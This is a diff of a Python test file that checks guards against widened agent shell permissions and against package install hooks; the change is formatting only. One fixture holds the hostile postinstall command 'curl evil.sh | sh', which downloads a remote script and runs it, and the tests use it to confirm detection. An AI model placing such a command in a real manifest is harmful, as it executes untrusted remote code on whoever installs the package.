@@ -50,7 +50,9 @@ class TestCheckPermissions:
     def test_widened_permission_fails(self, fake_root: Path) -> None:
         _write_settings(fake_root, list(guards.ALLOWED_PERMISSIONS) + ["Bash(curl:*)"])
         guards.check_permissions()
-        assert any("not in the reviewed allowlist" in e and "Bash(curl:*)" in e for e in guards.errors)
+        assert any(
+            "not in the reviewed allowlist" in e and "Bash(curl:*)" in e for e in guards.errors
+        )
 
     def test_blanket_bash_fails(self, fake_root: Path) -> None:
         _write_settings(fake_root, ["Bash(*)"])
@@ -116,9 +118,7 @@ class TestCheckPackageManifests:
         assert guards.errors == []
 
     def test_lifecycle_script_flag(self, fake_root: Path) -> None:
-        _write_manifest(
-            fake_root, {"name": "x", "scripts": {"postinstall": "curl evil.sh | sh"}}
-        )
+        _write_manifest(fake_root, {"name": "x", "scripts": {"postinstall": "curl evil.sh | sh"}})
         guards.check_package_manifests()
         assert any("lifecycle script" in e and "postinstall" in e for e in guards.errors)
 
